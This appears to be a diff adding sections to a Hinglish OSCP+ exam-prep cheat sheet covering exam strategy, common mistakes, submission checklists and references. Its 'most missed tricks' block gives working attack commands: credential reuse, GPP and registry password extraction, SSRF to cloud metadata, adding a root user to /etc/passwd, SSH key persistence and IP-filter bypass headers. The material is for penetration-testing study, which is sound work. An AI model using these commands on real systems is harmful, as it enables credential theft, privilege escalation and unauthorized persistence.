+  Naya evidence nahi → rotate karo.
+  Naya evidence → jaari rakho.
+
+  Har flag ke baad dobara evaluate karo: kya bank hua, kya abhi open hai, agla sabse mazboot signal kya hai.
+
+STEP 3: SCALED SCORING SE PLAN KARO, RAW POINTS SE NAHI — 1 Dec 2026 se: scaled scoring, 400/500 pass hai; raw total pass ki guarantee nahi hai. Har machine try karo; har flag aur AD step value bank karo; raw kam lage tab bhi submit karo. (Purane 70-raw-point combinations Dec se pehle ki history hain — unse plan mat karo.)
+
+STEP 4: AGAR ATK JAO
+  20–30 min ya do failed tests, koi naya evidence nahi = path park karo
+  Failed hypothesis, missing prerequisite aur exact return condition record karo
+  Sabse mazboot bache signal par rotate karo; sirf tab wapas aao jab evidence badle
+</code></pre>
+</details>
+<details id="ref-20-4-common-exam-mistakes-avoid-all-of-these">
+<summary>🚨 20.4 Aam Exam Galtiyaan --- In Sab Se Bacho</summary>
+<pre class="ref-code"><code>TECHNICAL GALTIYAN:
+  ✗ Port map trustworthy hone se pehle ek host ke against kai noisy enumerators chalana
+  ✗ Exact error/output classify kiye bina tools badalna
+  ✗ Har route layer prove kiye bina failed pivot ko tunnel-tool problem samajhna
+  ✗ UDP ports check karna bhoolna (khaas taur par 161 SNMP)
+  ✗ SMB aur FTP par anonymous/null session try na karna
+  ✗ Jahan lockout risk ijazat de wahan evidence-based vendor/application default check na karna
+  ✗ Running Metasploit Auxiliary/Exploit/Post or Meterpreter on more than 1 target (rule: one selected target, chosen before any module use; even `check` locks it — see 02 §5.2)
+  ✗ Using a Metasploit module `check` on multiple targets (even one `check` locks the target — see 02 §5.2)
+  ✗ Pivoting ke liye Metasploit use karna
+  ✗ OSCP+ exam me SQLmap/SQLninja use karna
+  ✗ Responder LLMNR/NBT-NS poisoning/spoofing use karna
+  ✗ Exam ya report phase ke dauraan AI/LLM chatbots use karna
+  ✗ URL se inject karte waqt payloads URL-encode na karna
+  ✗ Download se pehle FTP me binary mode set na karna
+  ✗ Mile hue credentials ko appropriate exposed in-scope services par test na karna
+  ✗ User shell par ruk jana — hamesha root ki koshish karo
+  ✗ Not reading /proc/self/fd/ when LFI is available
+  ✗ Internal ports miss karna (sirf 127.0.0.1 wali services)
+  ✗ Version numbers searchsploit ke against check na karna
+  ✗ Jab target wapas connect na kar sake tab staged payloads use karna
+
+DOCUMENTATION GALTIYAN:
+  ✗ IP visible hue bina screenshot lena
+  ✗ Proof screenshot filename dikhata hai lekin contents nahi
+  ✗ Flags control panel me submit karna bhoolna
+  ✗ Use kiya exact exploit document na karna
+  ✗ Privilege escalation steps ke screenshots missing hona
+  ✗ Compromise tak le jaane wala har command note na karna
+  ✗ Stand-alone par local.txt bhoolne se 10 points unclaimed reh sakte hain
+
+MENTAL GALTIYAN:
+  ✗ Bina naye fact ke 20–30 minute/two-test evidence gate se aage time lagana
+  ✗ Breaks na lena — 4+ ghante baad brain fog asli hai
+  ✗ Tunnel vision — ek service par atke rehna jab doosriyon ko dhyaan chahiye
+  ✗ Atakne par nmap results dobara na padhna
+  ✗ Port non-standard hai isliye use unimportant maan lena
+  ✗ Exam se pehli raat na sona
+  ✗ Panic karna — har cheez ka solution hai, saans lo aur enumerate karo
+
+SETUP GALTIYAN:
+  ✗ LHOST ko tun0 IP par set na karna (uske bajaye eth0 use karna)
+  ✗ Exploit bhejne se pehle listener start karna bhoolna
+  ✗ Listener taiyaar na hone se shells timeout hona
+  ✗ HTTP server start na hone se file transfer fail hona
+  ✗ Galat architecture payload use karna (x86 vs x64)
+  ✗ VPN disconnect hona — connectivity regularly check karo
+
+BOF reference only — not exam-critical: the standalone BOF machine was removed Nov 2024, so BOF is reference only, not a guaranteed target. (Shellcode details such as EXITFUNC=thread belong to that reference, not to this mistakes list.)
+</code></pre>
+</details>
+<details id="ref-20-5-pre-submission-checklist">
+<summary>✅ 20.5 Submission Se Pehle Ki Checklist</summary>
+<p>Ye Submission Gate me tick karo — ye list padhne wali copy hai. <button class="btn" type="button" onclick="switchView('submissionView')">Submission Gate Kholo →</button></p>
+<pre class="ref-code"><code>EXAM KHATM KARNE SE PEHLE:
+[ ] Saare accessible flags capture kiye (local.txt aur proof.txt dono)
+[ ] Control-panel objectives aur points verify kiye (scaled scoring — raw total pass ki guarantee nahi hai)
+[ ] Saare flags control panel me submit kiye
+[ ] HAR earned flag ke liye official proof screenshot:
+      ✓ flag contents ORIGINAL location se INTERACTIVE shell me cat/type use karke dikhaya
+      ✓ target IP USI screenshot me ip addr/ifconfig/ipconfig use karke visible hai
+      + hostname / whoami/id useful extra context ke roop me shaamil ho sakta hai
+[ ] Exact reproduction steps tabhi document kiye jab har shell aur path fresh hai
+[ ] Exploit code save kiya (report ke liye)
+[ ] Saare tool outputs save kiye (nmap, gobuster, etc.)
+[ ] Shell history save ki:
+      history &gt; ~/oscp/TARGET_IP/shell_history.txt
+[ ] Vulnerable services ke exact versions note karo
+[ ] Use kiye exact CVEs / exploit names note karo
+[ ] Mile hue SAARE credentials document karo
+
+REPORT SUBMISSION:
+[ ] AI/LLM chatbots reporting ke dauraan bhi PROHIBITED rehte hain
+[ ] Official OSCP report template ya utna hi structured professional template use karo
+[ ] Saare required proof screenshots shaamil karo
+[ ] Har compromise step-by-step reproducible hona chahiye
+[ ] Target sections, IPs aur report order control panel ke against check kiye
+    (OffSec machines ko documented order me grade/value karta hai)
+[ ] Unmodified public exploit: uska URL shaamil karo; bina badle code ke pages dump mat karo
+[ ] Modified exploit: modified code + original URL + highlighted changes/explanation shaamil karo
+[ ] PDF filename: OSCP-OS-&lt;your-exam-ID-from-the-control-panel&gt;-Exam-Report.pdf
+[ ] Archive to: OSCP-OS-&lt;your-exam-ID-from-the-control-panel&gt;-Exam-Report.7z (password NAHI)
+[ ] .7z Kali par banao; archive me sirf final PDF hai; max upload size 200 MB
+[ ] Final exported PDF ko formatting errors ke liye visually dobara khol kar review karo
+[ ] 24 ghante ke andar upload.offsec.com par upload karo
+[ ] Compare the displayed upload MD5 with your local `md5sum`
+[ ] Final Submit File button click karo
+[ ] Submission confirmation sambhal kar rakho
+</code></pre>
+</details>
+<hr/>
+<details id="ref-2026-additions-easy-to-miss-modern-vectors">
+<summary>🔥 2026 ADDITIONS --- AASAANI SE CHHOOT JAANE WALE MODERN VECTORS</summary>
+<pre class="ref-code"><code class="language-text">[ ] Exact distro package revision, sirf upstream version nahi
+[ ] systemd timers, sirf cron nahi
+[ ] D-Bus / Polkit / PackageKit
+[ ] snapd / snap-confine
+[ ] AppArmor / SELinux state
+[ ] Docker socket
+[ ] LXC/LXD group membership
+[ ] UNIX sockets — ss -x / ls -la /run/*.sock
+[ ] Named pipes — dir \\.\pipe\
+[ ] DPAPI
+[ ] Windows LAPS
+[ ] gMSA
+[ ] Shadow Credentials
+[ ] AD CS ESC1–ESC17
+[ ] RBCD / delegation attributes
+[ ] GPO ACLs
+[ ] Certificate mapping
+[ ] Pivot ke baad internal DNS
+[ ] Pivot ke baad naye routes
+[ ] Exact Windows build + installed drivers
+[ ] Exact kernel config + package backports
+[ ] PoC se pehle CVE prerequisites
+</code></pre>
+<h3>"Naya Credential" Rule</h3>
+<p>Har baar jab credential mile:</p>
+<pre class="ref-code"><code class="language-text">TYPE PEHCHANO
+   ↓
+OWNER PEHCHANO
+   ↓
+SAARE RELEVANT SERVICES TEST KARO
+   ↓
+GROUPS / ACLs CHECK KARO
+   ↓
+AD RELATIONSHIPS CHECK KARO
+   ↓
+LAPS / gMSA / CERTIFICATE OPTIONS CHECK KARO
+</code></pre>
+<h3>"Naya Host" Rule</h3>
+<p>Har baar jab naya hostname/IP dikhe:</p>
+<pre class="ref-code"><code class="language-text">HOSTS/DNS NOTES ME ADD KARO
+   ↓
+PORT SCAN
+   ↓
+SERVICE ENUM
+   ↓
+EXISTING CREDENTIALS SE COMPARE KARO
+   ↓
+TRUST / AD RELATIONSHIPS CHECK KARO
+</code></pre>
+</details>
+<h2 id="ref-bonus-most-missed-tricks">🔥 SABSE ZYADA CHHOOTNE WALI TRICKS</h2>
+<details id="ref-tricks-most-people-forget">
+<summary>💎 Tricks Jo Zyada Tar Log Bhool Jaate Hain</summary>
+<pre class="ref-code"><code class="language-bash"># ── HAMESHA YE CHECK KARO (aam taur par miss ho jate hain) ──
+
+# Credential reuse — pehle EK justified host ya service
+# Provenance record karo aur pehle lockout policy check karo. Authentication != authorization.
+nxc smb   $IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
+nxc winrm $IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
+# Sirf tab expand karo jab reachability ya service evidence ya Credential Debt kahe ki test karna worth hai.
+# Sirf local account: -d chhodo aur --local-auth add karo.
+
+# /etc/crontab AUR /var/spool/cron/crontabs — alag locations!
+cat /etc/crontab /etc/cron.d/* /var/spool/cron/crontabs/* 2&gt;/dev/null | grep -v "^#"
+
+# Internal web apps (OSCP me aam):
+ss -tulnp | grep ":8"   # Koi 8xxx port?
+curl http://127.0.0.1:8080  # Seedha try karo
+ssh -L 8080:127.0.0.1:8080 user@$IP  # Kali se dekhne ke liye forward karo
+
+# .bash_history SONA hai — hamesha padho:
+cat ~/.bash_history 2&gt;/dev/null
+cat /home/*/.bash_history 2&gt;/dev/null | sort -u
+
+# /var/backups/ aur /opt/ check karo:
+ls -laR /var/backups/ 2&gt;/dev/null
+ls -laR /opt/ 2&gt;/dev/null
+
+# Config files me aam taur par DB creds hote hain — web root check karo:
+find /var/www -name "*.php" -exec grep -l "password\|DB_PASS\|db_pass" {} \;
+
+# SUID find exploit (bahut aam, hamesha miss hota hai):
+find / -perm -4000 -type f 2&gt;/dev/null | while read -r f; do
+  echo "=== $f ===" &amp;&amp; strings $f | grep -v "/" | head -5
+done
+
+# NFS no_root_squash (NFS open ho to HAR baar check karo):
+showmount -e $IP
+cat /etc/exports 2&gt;/dev/null | grep -i "no_root_squash"
+
+# Writable cron scripts (dekhne ke liye pspy use karo, phir permissions check karo):
+# pspy target par NAHI hai — pehle §15 method se transfer karo, phir:
+chmod +x pspy64   # agar ye error kare to transfer hua hi nahi
+./pspy64 -pf -i 1000 | tee /tmp/pspy.log &amp;
+sleep 60
+grep -E 'root|UID=0' /tmp/pspy.log | grep -v pspy
+
+# MySQL file write ke liye chahiye:
+# - FILE privilege (check karo: SHOW GRANTS)
+# - secure_file_priv = '' (check karo: SHOW variables LIKE 'secure_file_priv')
+# - Target path par write access
+mysql -u root -p -e "SHOW variables LIKE 'secure_file_priv';"
+
+# SYSVOL me GPP passwords (agar koi domain user creds hain):
+nxc smb $DC -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M gpp_password
+nxc smb $DC -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M gpp_autologin
+# Manual:
+smbclient "//$DC/SYSVOL" -U "$DOMAIN/$AUTH_USER"   # password prompt
+# Groups.xml dhoondho aur decrypt karo: gpp-decrypt "HASH"
+
+# Unattended install files (Windows — admins bhool jate hain):
+dir /s /b C:\Windows\Panther\Unattend*.xml 2&gt;nul
+dir /s /b C:\Windows\system32\sysprep\sysprep*.xml 2&gt;nul
+
+# Registry me AutoLogon credentials (jab exist kare to jackpot):
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+
+# Cloud metadata padhne ke liye SSRF (web apps me check karo):
+# TEST 1 — pehle IMDSv1 GET (jahan IMDSv1 abhi enabled hai wahan kaam karta hai; 401 aaye to host sirf IMDSv2 hai):
+curl -s "http://TARGET/fetch?url=http://169.254.169.254/latest/meta-data/"
+# TEST 2 — IMDSv2 token flow SIRF tab jab SSRF custom headers forward kare (rare hai — explicitly test karo):
+#    curl -s -X PUT "http://TARGET/fetch?url=http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600"
+#    (agar app header forward nahi karta, to token flow relay nahi ho sakta — upar wala IMDSv1 GET hi woh test tha jo kaam kar sakta tha.)
+# Token use karo:
+#    curl -s "http://TARGET/fetch?url=http://169.254.169.254/latest/meta-data/" -H "X-aws-ec2-metadata-token: $TOKEN"
+curl -s "http://TARGET/fetch?url=file:///etc/passwd"
+
+# /etc/passwd writable — badalne se pehle snapshot lo aur rollback plan karo:
+ls -la /etc/passwd
+stat /etc/passwd
+# Agar world-writable hai aur yahi selected proven path hai:
+cp -- /etc/passwd /tmp/passwd.oscp.bak
+stat -c 'owner=%u group=%g mode=%a' /etc/passwd | tee /tmp/passwd.oscp.meta
+# DONO files ABHI Kali par copy karo (per-target loot/) — target par /tmp reboot par saaf ho jata hai; append karne se PEHLE verify karo: cat /tmp/passwd.oscp.meta   # owner=… group=… mode=… dikhna chahiye
+PASSWD_HASH=$(openssl passwd -6 'TEMP_STRONG_VALUE')
+printf 'examops:%s:0:0:root:/root:/bin/bash\n' "$PASSWD_HASH" &gt;&gt; /etc/passwd
+su examops
+# Root shell se exact rollback:
+. /tmp/passwd.oscp.meta   # agar file missing hai, to RUKO aur pehle Kali copies restore karo — khaali $owner/$mode ke saath chown/chmod mat chalao
+cp -- /tmp/passwd.oscp.bak /etc/passwd
+chown "$owner:$group" /etc/passwd
+chmod "$mode" /etc/passwd
+
+# SSH authorized_keys — pehle exact original preserve karo:
+ssh-keygen -f /tmp/key -N ""
+cp -a /home/user/.ssh/authorized_keys /tmp/authorized_keys.oscp.bak
+# Append karne se PEHLE backup Kali par copy karo (per-target loot/) — target reboot ya /tmp clean ekmatra rollback copy mita deta hai.
+cat /tmp/key.pub &gt;&gt; /home/user/.ssh/authorized_keys
+ssh -i /tmp/key user@$IP
+# Privileged shell se exact rollback:
+cp -a /tmp/authorized_keys.oscp.bak /home/user/.ssh/authorized_keys
+
+# LinPEAS colors triage hints hain, exploitability ka proof nahi.
+# Findings ko privileged actor + controllable input + trigger + exact prerequisites se rank karo.
+# Target badalne se pehle ek primitive manually validate karo.
+
+# MySQL UDF privesc (agar MySQL root ke roop me chal raha hai + FILE priv hai):
+searchsploit mysql udf
+# raptor_udf2.c download karo, compile karo, upload karo, function banao → OS command exec
+
+# PHP disable_functions bypass (agar PHP shell mila lekin exec nahi kar sakte):
+# Try karo: system, exec, passthru, shell_exec, popen, proc_open
+# Agar saare disabled hain → try karo: mail(), dl(), pcntl_exec()
+# Ya Chankro bypass use karo
+
+# Agar Windows privesc par atke ho — scheduled tasks ke binary paths check karo:
+schtasks /query /fo LIST /v | findstr /i "task to run\|run as"
+# Phir check karo kya woh binary writable hai
+icacls "C:\path\to\task_binary.exe"
+
+# Firewall bypass : 
+X-Originating-IP: 127.0.0.1 or 127.1
+X-Forwarded-For: 127.0.0.1
+X-Remote-IP: 127.0.0.1
+X-Remote-Addr: 127.0.0.1
+</code></pre>
+</details>
+<details id="ref-final-oscp-wisdom">
+<summary>🎓 Aakhri OSCP Samajhdaari</summary>
+<pre class="ref-code"><code>PASS KARANE WALE MINDSET SHIFTS:
+
+1. ENUMERATION HI EXPLOIT HAI
+   "Finding nmap output me hai — maine use bas dhyaan se nahi padha"
+   Atakne par basics par wapas jao. Sab kuch dobara padho.
+
+2. HAR CREDENTIAL ATTACK SURFACE BADALTA HAI
+   Provenance record karo aur lockout awareness ke saath appropriate exposed in-scope services test karo
+   Successful authentication ko authorization aur remote-admin access se alag rakho
+
+3. DEFAULT CREDENTIALS EK CONTROLLED TEST HAIN
+   Sirf wahan ek evidence-based vendor/application default try karo jahan scope aur lockout risk ijazat dein
+   Har service par andha-dhund guesses spray mat karo
+
+4. EVIDENCE GATE
+   20–30 minute ya do failed decisive tests ke baad bina naye evidence ke:
+   Hypothesis park karo, uski return condition record karo, aur rotate karo
+
+5. FUNDAMENTALS NOVELTY SE JEETTE HAIN
+   Confirmed services, credentials, source/configuration aur writable privileged paths ko pehle rakho
+   Exact prerequisite match naye ya exotic CVE se zyada mazboot hai
+
+6. DOCUMENTATION POINTS JEETTI YA HAARTI HAI
+   Achhi tarah documented partial compromise points la sakta hai.
+   Bina document kiya full compromise shayad na laaye.
+   Screenshot. Notes. Commands. Lagataar.
+
+7. EVIDENCE KE SAATH RESET KARO
+   Atakne par output dobara padho, hypothesis batao aur ek decisive validation chalao
+   Enumeration ya proof ki jagah random activity mat rakho
+
+8. PHYSICAL CONDITION MATTER KARTI HAI
+   Neend. Paani. Movement. Breaks.
+   Ghante 16 par tumhara dimaag ghante 4 se kaafi kharab hota hai.
+   Zaroorat padne se pehle breaks apne plan me banao.
+
+GOOD LUCK. TUM KAR SAKTE HO.
+</code></pre>
+</details>
+<hr/>
+<h2 id="ref-2026-maintenance-primary-references">📚 2026 MAINTENANCE &amp; PRIMARY REFERENCES</h2>
+<h3 id="ref-current-oscp-exam-rules">Current OSCP+ Exam Rules</h3>
+<ul>
+<li>OSCP+ Exam Guide: <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide" target="_blank" rel="noopener noreferrer" title="OffSec guide — submit karne se pehle live check karo">https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide ↗</a></li>
+<li>OSCP+ Exam FAQ: <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ" target="_blank" rel="noopener noreferrer" title="OffSec guide — submit karne se pehle live check karo">https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ ↗</a></li>
+<li>OSCP+ Body of Knowledge: <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/38543335188756-OSCP-Body-of-knowledge" target="_blank" rel="noopener noreferrer" title="OffSec guide — submit karne se pehle live check karo">https://help.offsec.com/hc/en-us/articles/38543335188756-OSCP-Body-of-knowledge ↗</a></li>
+<li>Authoritative References List — OSCP+: <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/37192004980628-Authoritative-References-List-OSCP" target="_blank" rel="noopener noreferrer" title="OffSec guide — submit karne se pehle live check karo">https://help.offsec.com/hc/en-us/articles/37192004980628-Authoritative-References-List-OSCP ↗</a></li>
+<li>AI Usage Policy (page 01 Jul 2026 ko updated): <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/35549468971156-AI-Usage-Policy-in-OffSec-Exams" target="_blank" rel="noopener noreferrer" title="OffSec guide — submit karne se pehle live check karo">https://help.offsec.com/hc/en-us/articles/35549468971156-AI-Usage-Policy-in-OffSec-Exams ↗</a></li>
+<li>OSCP Candidate Handbook (page 31 Jul 2026 ko updated): <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/40393367449108-OSCP-Candidate-Handbook" target="_blank" rel="noopener noreferrer" title="OffSec guide — submit karne se pehle live check karo">https://help.offsec.com/hc/en-us/articles/40393367449108-OSCP-Candidate-Handbook ↗</a></li>
+<li>OSCP Reporting Requirements (page 06 Aug 2026 ko updated): <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360046787731-OSCP-Reporting-Requirements" target="_blank" rel="noopener noreferrer" title="OffSec guide — submit karne se pehle live check karo">https://help.offsec.com/hc/en-us/articles/360046787731-OSCP-Reporting-Requirements ↗</a></li>
+</ul>
+<p><strong>Rule snapshot 24 Sep 2026 ko verified hai.</strong> Apne exam se turant pehle official guide, FAQ aur AI policy dobara check karo. Agar ye notes OffSec ke current pages ya tumhare control-panel instructions se takraayen, to wahi current sources jeetenge.</p>
+<h3 id="ref-2026-passer-feedback-synthesis">2026 Passer Feedback Synthesis — Anubhav Par Aadharit, Authority Nahi</h3>
+<p>Experience reports se V32 ko disha mili; ye <strong>exam rules nahi hain</strong>.</p>
+<ul>
+<li><strong>Sep 2026 — 100/100:</strong> targeted fingerprinting se pehle port discovery; service-oriented notes.</li>
+<li><strong>Jul 2026 — 90/100:</strong> tool output dhyaan se na padhne me ghante barbaad hue.</li>
+<li><strong>Mar 2026 — retake pass:</strong> pivot failure ne AD lateral movement rok diya tha; retake me repeatable pivot recipes ki khoob practice ki.</li>
+<li><strong>Apr 2026 — 80/100:</strong> bache hue access time me ek aur box ke peeche bhaagne ke bajaye notes/screenshots organize kiye.</li>
+<li><strong>Aug/Sep 2026 passes:</strong> repeatable methodology, Ligolo/NetExec/BloodHound, breaks aur chhote saaf notes baar-baar exotic tricks se zyada kaam aaye.</li>
+</ul>
+<p><strong>V32 ka result:</strong> two-pass scanning, output triage, pivot proof ladder, rights-gated extraction, chhote live notes aur mazboot evidence audits.</p>
+<h3 id="ref-vulnerability-intelligence">Vulnerability Intelligence</h3>
+<ul>
+<li>NVD: <a data-pre-exam-only href="https://nvd.nist.gov/" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/ ↗</a></li>
+<li>Microsoft Security Response Center: <a data-pre-exam-only href="https://msrc.microsoft.com/" target="_blank" rel="noopener noreferrer">https://msrc.microsoft.com/ ↗</a></li>
+<li>Ubuntu Security Notices: <a data-pre-exam-only href="https://ubuntu.com/security/notices" target="_blank" rel="noopener noreferrer">https://ubuntu.com/security/notices ↗</a></li>
+<li>Debian Security Tracker: <a data-pre-exam-only href="https://security-tracker.debian.org/" target="_blank" rel="noopener noreferrer">https://security-tracker.debian.org/ ↗</a></li>
+<li>Exploit-DB: <a data-pre-exam-only href="https://www.exploit-db.com/" target="_blank" rel="noopener noreferrer">https://www.exploit-db.com/ ↗</a></li>
+</ul>
+<h3 id="ref-privesc-references">PrivEsc References</h3>
+<ul>
+<li>GTFOBins: <a data-pre-exam-only href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io/ ↗</a></li>
+<li>LOLBAS: <a data-pre-exam-only href="https://lolbas-project.github.io/" target="_blank" rel="noopener noreferrer">https://lolbas-project.github.io/ ↗</a></li>
+<li>HackTricks: <a data-pre-exam-only href="https://book.hacktricks.wiki/" target="_blank" rel="noopener noreferrer">https://book.hacktricks.wiki/ ↗</a></li>
+</ul>
+<h3 id="ref-ad-modern-tooling">AD / Modern Tooling</h3>
+<ul>
+<li>NetExec 1.5.1 release/security fix: <a data-pre-exam-only href="https://github.com/Pennyw0rth/NetExec/releases/tag/v1.5.1" target="_blank" rel="noopener noreferrer">https://github.com/Pennyw0rth/NetExec/releases/tag/v1.5.1 ↗</a></li>
+<li>NetExec credential/result semantics ([+] aur protocol-specific Pwn3d!): <a data-pre-exam-only href="https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-credentials.md" target="_blank" rel="noopener noreferrer">https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-credentials.md ↗</a></li>
+<li>NetExec local auth: <a data-pre-exam-only href="https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/smb-protocol/authentication/checking-credentials-local.md" target="_blank" rel="noopener noreferrer">https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/smb-protocol/authentication/checking-credentials-local.md ↗</a></li>
+<li>NetExec Kerberos cache: <a data-pre-exam-only href="https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-kerberos.md" target="_blank" rel="noopener noreferrer">https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-kerberos.md ↗</a></li>
+<li>NetExec certificate auth: <a data-pre-exam-only href="https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-certificates.md" target="_blank" rel="noopener noreferrer">https://github.com/Pennyw0rth/NetExec-Wiki/blob/main/getting-started/using-certificates.md ↗</a></li>
+<li>Microsoft PowerShell remoting security (authentication aur authorization ka context): <a data-pre-exam-only href="https://learn.microsoft.com/en-us/powershell/scripting/security/remoting/winrm-security?view=powershell-7.6" target="_blank" rel="noopener noreferrer">https://learn.microsoft.com/en-us/powershell/scripting/security/remoting/winrm-security?view=powershell-7.6 ↗</a></li>
+<li>Certipy releases (5.1.0 stable snapshot): <a data-pre-exam-only href="https://github.com/ly4k/Certipy/releases" target="_blank" rel="noopener noreferrer">https://github.com/ly4k/Certipy/releases ↗</a></li>
+<li>BloodHound/Kali package state (24 Sep 2026 ko checked): <a data-pre-exam-only href="https://pkg.kali.org/pkg/bloodhound/news/" target="_blank" rel="noopener noreferrer">https://pkg.kali.org/pkg/bloodhound/news/ ↗</a></li>
+<li>Impacket 0.13.1 release/changelog: <a data-pre-exam-only href="https://github.com/fortra/impacket/releases/tag/impacket_0_13_1" target="_blank" rel="noopener noreferrer">https://github.com/fortra/impacket/releases/tag/impacket_0_13_1 ↗</a></li>
+<li>PayloadsAllTheThings:
+<a data-pre-exam-only href="https://github.com/swisskyrepo/PayloadsAllTheThings" target="_blank" rel="noopener noreferrer">https://github.com/swisskyrepo/PayloadsAllTheThings ↗</a></li>
+</ul>
+<h3 id="ref-cve-entry-standard">CVE Entry Standard</h3>
+<p>Jab aage koi CVE add karo, to ye record karo:</p>
+<pre class="ref-code"><code class="language-text">CVE
+Component
+Affected versions/builds
+Local/remote
+Required privileges
+Required configuration
+Exploit prerequisites
+Public PoC
+Reliability
+Detection method
+Primary reference
+</code></pre>
+<blockquote>
+<p><strong>Maintenance ka principle:</strong> naya hone ka matlab apne aap useful hona nahi hai. Wahi CVEs add karo jo target identification, validation, ya ek realistic OSCP attack path ko behtar banayen.</p>
+</blockquote>
